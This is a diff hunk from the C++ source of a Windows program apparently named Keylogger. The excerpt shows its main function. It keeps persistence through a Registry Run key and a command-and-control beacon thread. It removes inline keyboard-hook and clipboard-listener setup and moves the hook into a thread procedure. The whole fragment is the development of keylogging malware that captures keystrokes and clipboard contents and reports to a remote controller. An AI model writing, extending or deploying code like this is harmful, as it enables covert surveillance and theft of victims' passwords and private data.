@@ -18,30 +18,12 @@ int main(int argc, char* argv[]) {
     if (!WriteRegistryRun(exePath)) {
         std::cerr << "Persistence via Registry Run Key failed." << std::endl;
     }
-
-    HHOOK hKeyboardHook = SetWindowsHookEx(
-        WH_KEYBOARD_LL,
-        kl.KBHook,
-        GetModuleHandle(NULL),
-        0
-    );
-
-    if (hKeyboardHook == NULL) {
-        std::cerr << "Kb Hook Installation Failed: " << GetLastError() << std::endl;
-        return 1;
-    }
-
-    HWND hwnd = kl.CreateCbWindow();
-    AddClipboardFormatListener(hwnd);
     
-    std::thread getMsg(&Keylogger::GetMessageLoop);
+    std::thread getMsg(&Keylogger::KBHookThreadProc);
     std::thread C2Beacon(beaconLoop);
 
     getMsg.join();
     C2Beacon.join();
-
-    UnhookWindowsHookEx(hKeyboardHook);
-    RemoveClipboardFormatListener(hwnd);
 
     return 0;
 }
